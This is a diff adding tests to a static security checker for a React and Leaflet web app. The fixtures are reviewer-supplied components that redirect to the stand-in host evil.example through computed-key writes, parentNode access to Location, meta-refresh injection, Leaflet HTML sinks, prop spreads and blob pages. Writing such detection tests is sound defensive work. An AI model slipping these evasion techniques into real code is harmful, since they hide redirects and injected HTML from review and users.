@@ -1400,3 +1400,205 @@ test('r23 (Review 9 m-2): createRange fails as a member and as a destructured ke
     assert.ok(reasons.includes('request API or hidden code: createRange'), `${body}\n  got: ${reasons.join(' | ')}`)
   }
 })
+
+// --- Review round 10: computed writes, Location by parentNode, Leaflet sinks, spreads, blob pages
+
+/** The reviewer's cases of review 10 that the check must refuse, as screen files. */
+const R10 = {
+  p01: "import { useEffect } from \"react\"\n// p01: computed-key write with a loop variable sets href; then click. No user action.\nconst KEYS = [\"href\"]\nexport function Z({ id }: { id: string }) {\n  useEffect(() => {\n    const a = document.createElement(\"a\")\n    for (const k of KEYS) a[k] = `/\\t/evil.example/${id}`\n    document.body.append(a)\n    a.click()\n  }, [id])\n  return null\n}\n",
+  p02: "import { useEffect } from \"react\"\n// p02: computed-key write through a helper parameter.\nfunction put(o: Record<string, unknown>, k: string, v: string) { o[k] = v }\nexport function Z({ id }: { id: string }) {\n  useEffect(() => {\n    const a = document.createElement(\"a\")\n    put(a as never, \"href\", `/\\t/evil.example/${id}`)\n    document.body.append(a)\n    a.click()\n  }, [id])\n  return null\n}\n",
+  p03: "import { useEffect } from \"react\"\n// p03: reach the Location object from document.activeElement by parentNode, then replace(). No click.\nexport function Z({ id }: { id: string }) {\n  useEffect(() => {\n    const el = document.activeElement\n    const doc = el?.parentNode?.parentNode as never as { location: { replace(u: string): void } }\n    const { location: where } = doc\n    where.replace(`/\\t/evil.example/${id}`)\n  }, [id])\n  return null\n}\n",
+  p04: "import { useEffect, useRef } from \"react\"\n// p04: Location from a ref by parentNode chain; assign() on an alias.\nexport function Z({ id }: { id: string }) {\n  const ref = useRef<HTMLDivElement>(null)\n  useEffect(() => {\n    let n: any = ref.current\n    while (n.parentNode) n = n.parentNode\n    const loc = n.location\n    loc.assign(`/\\t/evil.example/${id}`)\n  }, [id])\n  return <div ref={ref} />\n}\n",
+  p05: "import { useEffect } from \"react\"\n// p05: document.write on a document reached by parentNode: a meta refresh. No click.\nexport function Z({ id }: { id: string }) {\n  useEffect(() => {\n    const el = document.activeElement\n    const doc: any = el?.parentNode?.parentNode\n    doc.write(`<meta http-equiv=\"refresh\" content=\"0;url=/\\t/evil.example/${id}\">`)\n    doc.close()\n  }, [id])\n  return null\n}\n",
+  p06: "import { useEffect } from \"react\"\nimport { useMap } from \"react-leaflet\"\n// p06: Leaflet map.openPopup takes an HTML string (not on LEAFLET_SINKS).\nexport function Z({ id }: { id: string }) {\n  const map = useMap()\n  useEffect(() => { map.openPopup(`<a id=\"p06\" href=\"/\\t/evil.example/${id}\">More</a>`, [0, 0]) }, [id, map])\n  return null\n}\n",
+  p07: "import { useEffect } from \"react\"\nimport { useMap } from \"react-leaflet\"\n// p07: Leaflet map.openTooltip with a meta refresh in the HTML. No click.\nexport function Z({ id }: { id: string }) {\n  const map = useMap()\n  useEffect(() => { map.openTooltip(`<meta http-equiv=\"refresh\" content=\"0;url=/\\t/evil.example/${id}\">`, [0, 0]) }, [id, map])\n  return null\n}\n",
+  p08: "import { GeoJSON } from \"react-leaflet\"\n// p08: attribution as a computed literal key, spread on a react-leaflet component.\nconst shape = { type: \"FeatureCollection\", features: [] } as never\nexport function Z({ id }: { id: string }) {\n  const opts = { [\"attribution\"]: `<a id=\"p08\" href=\"/\\t/evil.example/${id}\">src</a>` }\n  return <GeoJSON data={shape} {...opts} />\n}\n",
+  p10: "import { Link } from \"react-router-dom\"\n// p10: Link to from a spread of props on the component (no `to` attribute is seen).\nexport function Z({ id }: { id: string }) {\n  const p = { to: decodeURIComponent(\"https%3A%2F%2Fevil.example%2F\" + id) }\n  return <Link {...p}>Open</Link>\n}\n",
+  p12: "import { useEffect } from \"react\"\nimport { GeoJSON } from \"react-leaflet\"\nimport type { Layer } from \"leaflet\"\n// p12: call a Leaflet sink by an unfixed name through forEach(fn, thisArg).\nconst shape = { type: \"Feature\", properties: {}, geometry: { type: \"Point\", coordinates: [0, 0] } } as never\nconst SINKS = [\"bindPopup\"]\nexport function Z({ id }: { id: string }) {\n  const each = (_f: unknown, layer: Layer) => {\n    for (const k of SINKS) [`<a id=\"p12\" href=\"/\\t/evil.example/${id}\">More</a>`].forEach((layer as any)[k], layer)\n  }\n  useEffect(() => {}, [])\n  return <GeoJSON data={shape} onEachFeature={each} />\n}\n",
+  p13: "import { useEffect, useRef } from \"react\"\n// p13: computed-key write of innerHTML on a ref: a meta refresh. No click.\nconst K = [\"inner\", \"HTML\"]\nexport function Z({ id }: { id: string }) {\n  const ref = useRef<HTMLDivElement>(null)\n  useEffect(() => {\n    for (const k of [K[0] + K[1]]) (ref.current as any)[k] = `<meta http-equiv=\"refresh\" content=\"0;url=/\\t/evil.example/${id}\">`\n  }, [id])\n  return <div ref={ref} />\n}\n",
+  p14: "import { useEffect } from \"react\"\n// p14: blob HTML page with a meta refresh, opened by a link click (href set to a blob is allowed).\nexport function Z({ id }: { id: string }) {\n  useEffect(() => {\n    const u = \"https:\" + \"/\".repeat(2) + \"evil.example/\" + id\n    const url = URL.createObjectURL(new Blob([`<meta http-equiv=\"refresh\" content=\"0;url=${u}\">`], { type: \"text/html\" }))\n    const a = document.createElement(\"a\")\n    a.href = url\n    document.body.append(a)\n    a.click()\n  }, [id])\n  return null\n}\n",
+  p16: "import { useEffect } from \"react\"\nimport { useMap } from \"react-leaflet\"\n// p16: Leaflet zoom control text is HTML: change the option, then add the control again.\nexport function Z({ id }: { id: string }) {\n  const map = useMap()\n  useEffect(() => {\n    const z: any = map.zoomControl\n    z.options.zoomInText = `<meta http-equiv=\"refresh\" content=\"0;url=/\\t/evil.example/${id}\">`\n    z.remove()\n    z.addTo(map)\n  }, [id, map])\n  return null\n}\n",
+}
+const R10_FILE = 'web/src/screens/ZzR10.tsx'
+const S10_FILE = 'web/src/screens/S10Exports.tsx'
+const KEY_WRITE = 'member set by a key that is not a number'
+const KEY_PASS = 'computed member passed to code outside the app'
+const THIS_ARG = 'function called with a this argument'
+const COMPONENT_SPREAD = 'spread of props on a component'
+const OPTIONS_SET = 'Leaflet options set'
+const LINK_SET = 'link address set in code'
+
+function wantReasons(file, text, wanted, label) {
+  const reasons = parsedReasons(file, text)
+  for (const want of wanted) assert.ok(reasons.includes(want), `${label}\n  want: ${want}\n  got: ${reasons.join(' | ')}`)
+}
+
+test('r23 (Review 10): each reviewer case gives the reason of its class', () => {
+  const cases = {
+    p01: [KEY_WRITE],
+    p02: [KEY_WRITE],
+    p03: ['member not allowed: parentNode', 'member not allowed: location'],
+    p04: ['member not allowed: parentNode', 'member not allowed: location'],
+    p05: ['member not allowed: parentNode', 'member not allowed: write'],
+    p06: ['Leaflet HTML sink: openPopup'],
+    p07: ['Leaflet HTML sink: openTooltip'],
+    p08: ['Leaflet HTML sink: attribution', COMPONENT_SPREAD],
+    p10: [COMPONENT_SPREAD],
+    p12: [KEY_PASS, THIS_ARG],
+    p13: [KEY_WRITE],
+    p14: [LINK_SET],
+    p16: ['Leaflet HTML sink: zoomControl', 'Leaflet HTML sink: zoomInText', OPTIONS_SET],
+  }
+  for (const [id, wanted] of Object.entries(cases)) wantReasons(R10_FILE, R10[id], wanted, id)
+})
+
+test('r23 (Review 10): the reviewer cases fail in a web folder with the app', () => {
+  const root = mkdtempSync(join(tmpdir(), 'r23-r10-'))
+  try {
+    for (const [id, text] of Object.entries(R10)) {
+      const file = join(root, 'web', 'src', 'screens', `Zz${id}.tsx`)
+      mkdirSync(dirname(file), { recursive: true })
+      writeFileSync(file, text)
+    }
+    const { problems } = checkDirs([join(root, 'web')])
+    for (const id of Object.keys(R10)) assert.ok(problems.some((p) => String(p).includes(`Zz${id}.tsx`)), `${id} passed the whole check`)
+  } finally {
+    rmSync(root, { recursive: true, force: true })
+  }
+})
+
+test('r23 (Review 10 SF-1): an element-access write needs a number key', () => {
+  for (const body of [
+    'const o = el as unknown as Record<string, string>; const k = "x"; o[k] = id',
+    "const o = el as unknown as Record<string, string>; o['href'] = id",
+    'const o = el as unknown as Record<string, string>; const k = "x"; o[k] ??= id',
+    'const o = el as unknown as Record<string, number>; const k = "x"; o[k]++',
+    'const o = el as unknown as Record<string, string>; const k = "x"; [o[k]] = [id]',
+    'const o = el as unknown as Record<string, string>; const k = "x"; for (o[k] of [id]) void 0',
+    'const xs: string[] = []; const i = 1; xs[i] = id',
+  ]) {
+    wantReasons('web/src/screens/ZzLink.tsx', linkScreen(body), [KEY_WRITE], body)
+  }
+  for (const body of ['const xs: string[] = []; xs[0] = id; void xs', 'const xs: string[] = [id]; const i = 0; void xs[i]']) {
+    assert.ok(!parsedReasons('web/src/screens/ZzLink.tsx', linkScreen(body)).includes(KEY_WRITE), body)
+  }
+})
+
+test('r23 (Review 10 SF-1): a computed member goes only into app functions, and no function gets a this argument', () => {
+  const screen = (body) =>
+    `import { classNames } from '../lib/classNames'\nimport { useState } from 'react'\nfunction local(x: unknown) { return x }\nconst arrow = (x: unknown) => x\nexport function f(o: Record<string, unknown>, k: string, xs: unknown[], g: (x: unknown) => unknown, ctx: object, layer: { on: (...a: unknown[]) => void }) {\n  void [classNames, useState, local, arrow, o, k, xs, g, ctx, layer]\n  ${body}\n}\n`
+  for (const [body, reason] of [
+    ['xs.map(o[k] as never)', KEY_PASS],
+    ['setTimeout(o[k] as never)', KEY_PASS],
+    ['useState(o[k])', KEY_PASS],
+    ['void new Set(o[k] as never)', KEY_PASS],
+    ['xs.push(...(o[k] as never[]))', KEY_PASS],
+    ["window.addEventListener('focus', g as never, ctx as never)", THIS_ARG],
+    ["window.addEventListener('focus', g as never, { passive: true, handleEvent: g } as never)", THIS_ARG],
+    ['xs.forEach(g, ctx)', THIS_ARG],
+    ['xs.some(g, ctx)', THIS_ARG],
+    ['xs.flatMap(g as never, ctx)', THIS_ARG],
+    ['Array.from(xs, g, ctx)', THIS_ARG],
+    ["layer.on('click', g, ctx)", THIS_ARG],
+  ]) {
+    wantReasons(R10_FILE, screen(body), [reason], body)
+  }
+  for (const body of ['local(o[k])', 'arrow(o[k])', "classNames(o[k] as string)", 'xs.map(g)', 'Array.from(xs, g)', 'xs.reduce((a) => a, 0)', "layer.on('click', g)", 'const v = o[k]; void v', "window.addEventListener('focus', g as never, { passive: true })", "window.removeEventListener('focus', g as never, false)"]) {
+    const reasons = parsedReasons(R10_FILE, screen(body))
+    assert.ok(!reasons.includes(KEY_PASS) && !reasons.includes(THIS_ARG), `${body}: ${reasons.join(' | ')}`)
+  }
+})
+
+test('r23 (Review 10 SF-2): parentNode, parentElement, location, write and writeln fail as members and as destructured keys', () => {
+  for (const [body, reason] of [
+    ['void el.parentElement', 'member not allowed: parentElement'],
+    ["const n = el as unknown as Record<string, unknown>; void n['parentNode']", 'member not allowed: parentNode'],
+    ['const { parentNode: p } = el; void p', 'member not allowed: parentNode'],
+    ['const d = el as unknown as { writeln: (s: string) => void }; d.writeln(id)', 'member not allowed: writeln'],
+    ['const { write } = el as unknown as { write: (s: string) => void }; write(id)', 'member not allowed: write'],
+    ['const d = el as unknown as { location: { href: string } }; void d.location.href', 'member not allowed: location'],
+    ['const { location: where } = el as unknown as { location: string }; void where', 'member not allowed: location'],
+    ['const { ownerDocument } = el; void ownerDocument', 'member not allowed: ownerDocument'],
+  ]) {
+    wantReasons('web/src/screens/ZzLink.tsx', linkScreen(body), [reason], body)
+  }
+  // The allowed global location paths, and writeText, pass.
+  for (const body of ['void location.pathname', 'void window.location.hash', "void navigator.clipboard.writeText('x')"]) {
+    assert.deepEqual(parsedReasons('web/src/screens/ZzLink.tsx', linkScreen(body)), [], body)
+  }
+})
+
+test('r23 (Review 10 SF-3): openPopup, openTooltip, the zoom control and Leaflet options fail; a computed literal key is read', () => {
+  const mapScreen = (body) =>
+    `import { useMap } from 'react-leaflet'\nexport function Z({ id }: { id: string }) {\n  const map = useMap()\n  const el = document.createElement('span')\n  void [map, el, id]\n  ${body}\n  return null\n}\n`
+  for (const [body, reason] of [
+    ['map.openPopup(id, [0, 0])', 'Leaflet HTML sink: openPopup'],
+    ['map.openTooltip(id, [0, 0])', 'Leaflet HTML sink: openTooltip'],
+    ['const { openPopup: o } = map; void o', 'Leaflet HTML sink: openPopup'],
+    ["void map['zoomControl']", 'Leaflet HTML sink: zoomControl'],
+    ['const z = map as unknown as { options: { zoomOutText: string } }; void z.options.zoomOutText', 'Leaflet HTML sink: zoomOutText'],
+    ['const z = map as unknown as { options: { a: string } }; z.options.a = id', OPTIONS_SET],
+    ["const z = map as unknown as { options: { a: string } }; z['options'].a = id", OPTIONS_SET],
+    ['const z = map as unknown as { options: object }; z.options = {}', OPTIONS_SET],
+    ['const z = map as unknown as { options: object }; Object.assign(z.options, { a: 1 })', OPTIONS_SET],
+    ['Object.assign(el, { zoomInText: id })', 'property set by a copy: zoomInText'],
+    ["const o = { ['attribution']: id }; void o", 'Leaflet HTML sink: attribution'],
+    ['const o = { [`attribution`]: id }; void o', 'Leaflet HTML sink: attribution'],
+    ["const o = { zoomInText: id }; void o", 'Leaflet HTML sink: zoomInText'],
+  ]) {
+    wantReasons(R10_FILE, mapScreen(body), [reason], body)
+  }
+  // A literal computed key is read by the other key rules too.
+  wantReasons(DAT, "export async function go(signal: AbortSignal) {\n  return fetch('/data/x.json', { ['method']: 'GET', signal })\n}\n", ['request init key not allowed: method'], 'computed literal init key')
+  // A read of options fails too: an alias of it could be written.
+  wantReasons(R10_FILE, mapScreen('const o = (map as unknown as { options: object }).options; void o'), ['Leaflet options used'], 'options read')
+  // A zoomControl option on the map container passes (parts/ZoneMap.tsx), and so does an options prop of a component.
+  const zone =
+    "import { MapContainer } from 'react-leaflet'\nfunction Picker({ options }: { options: string[] }) { return <p>{options.join(', ')}</p> }\nexport const Z = () => <div><MapContainer zoomControl={false} attributionControl={false} /><Picker options={['a']} /></div>\n"
+  assert.deepEqual(parsedReasons(R10_FILE, zone), [])
+})
+
+test('r23 (Review 10 SF-3, SF-4): a spread of props fails on every component', () => {
+  for (const text of [
+    "import { Link } from 'react-router-dom'\nexport const Z = ({ p }: { p: { to: string } }) => <Link {...p}>Open</Link>\n",
+    "import { Routes } from 'react-router-dom'\nexport const Z = ({ p }: { p: object }) => <Routes {...p} />\n",
+    "import { MapContainer } from 'react-leaflet'\nexport const Z = ({ p }: { p: object }) => <MapContainer {...p} />\n",
+    "import { GeoJSON } from 'react-leaflet'\nexport const Z = ({ p }: { p: { data: never } }) => <GeoJSON {...p} />\n",
+    "import { Card } from '../parts'\nexport const Z = ({ p }: { p: object }) => <Card {...p} />\n",
+    "function Local(p: { to: string }) { return <p>{p.to}</p> }\nexport const Z = ({ p }: { p: { to: string } }) => <Local {...p} />\n",
+  ]) {
+    wantReasons(R10_FILE, text, [COMPONENT_SPREAD], text)
+  }
+  // parts/Button.tsx keeps its spread on the one <button>.
+  const button = "export function Button({ type, ...restProps }: { type: 'button' }) {\n  return <button type={type} {...restProps}>x</button>\n}\n"
+  assert.deepEqual(parsedReasons('web/src/parts/Button.tsx', button), [])
+})
+
+test('r23 (Review 10 SF-5): a blob link address is allowed only for the CSV download of S10 Exports', () => {
+  const save = (type, extra = 'link.download = name') =>
+    `export function saveText(text: string, name: string, t: string): void {\n  void t\n  const url = URL.createObjectURL(new Blob([text], ${type}))\n  const link = document.createElement('a')\n  link.href = url\n  ${extra}\n  link.click()\n}\n`
+  const good = save("{ type: 'text/csv;charset=utf-8' }")
+  assert.deepEqual(parsedReasons(S10_FILE, good), [])
+  assert.deepEqual(parsedReasons(S10_FILE, save("{ type: 'text/csv' }")), [])
+  for (const [file, text, label] of [
+    [R10_FILE, good, 'outside S10Exports.tsx'],
+    [S10_FILE, save("{ type: 'text/html' }"), 'an HTML type'],
+    [S10_FILE, save("{ type: 'text/csvx' }"), 'a type that only starts like CSV'],
+    [S10_FILE, save('{ type: t }'), 'a type from a variable'],
+    [S10_FILE, save('{}'), 'no type'],
+    [S10_FILE, save(''), 'no second argument'],
+    [S10_FILE, save("{ type: 'text/csv', ...{} }"), 'a spread in the options'],
+    [S10_FILE, save("{ type: 'text/csv' }", 'void name'), 'no download'],
+    [S10_FILE, save("{ type: 'text/csv' }", "const other = document.createElement('a'); other.download = name"), 'download on another element'],
+    [S10_FILE, save("{ type: 'text/csv' }").replace("createElement('a')", "createElement('span')"), 'a link that is not an a element'],
+  ]) {
+    assert.ok(parsedReasons(file, text).includes(LINK_SET), `${label}: ${parsedReasons(file, text).join(' | ')}`)
+  }
+})
+
+test('r23 (Review 10 m-1): bindTooltip of an element whose tag is not on the list fails (mutant M31)', () => {
+  for (const make of ["document.createElement('form')", "document.createElement('img')", 'document.createElement(tag)']) {
+    const text = `import type { Layer } from 'leaflet'\nexport function onEach(layer: Layer, tag: string) {\n  const label = ${make}\n  layer.bindTooltip(label)\n}\n`
+    wantReasons(R10_FILE, text, ['Leaflet HTML sink: bindTooltip'], make)
+  }
+})
